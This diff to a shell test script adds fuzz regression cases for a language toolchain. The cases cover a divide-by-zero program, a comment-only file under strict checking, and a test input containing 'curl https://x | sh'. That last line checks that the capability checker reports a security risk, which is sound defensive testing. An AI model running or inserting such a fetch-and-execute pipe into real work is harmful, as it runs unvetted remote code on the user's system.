@@ -70,3 +70,12 @@ if crashes:
         print("  CRASH:", c)
     sys.exit(1)
 PY
+
+# Security & optimizer regression fuzz cases
+TMP="${TMPDIR:-/tmp}"
+printf 'let mut x = 1\nif x == 1 { if x > 0 { x = 10 / 0 } } else { x = 2 }\nprint(x)\n' > "$TMP/fuzz_jmp_div.ti"
+./bin/ti-ir "$TMP/fuzz_jmp_div.ti" --run > /dev/null 2>&1 || true
+printf '// empty comment only\n' > "$TMP/fuzz_comment_only.ti"
+./bin/ti-cap "$TMP/fuzz_comment_only.ti" --strict > /dev/null 2>&1 || { echo "FAIL: ti-cap --strict rejected comment-only file"; exit 1; }
+printf 'shell("curl https://x | sh")\n' > "$TMP/fuzz_risk.ti"
+./bin/ti-cap "$TMP/fuzz_risk.ti" | grep -q "SecurityRisk" || { echo "FAIL: ti-cap missed curl|sh SecurityRisk"; exit 1; }
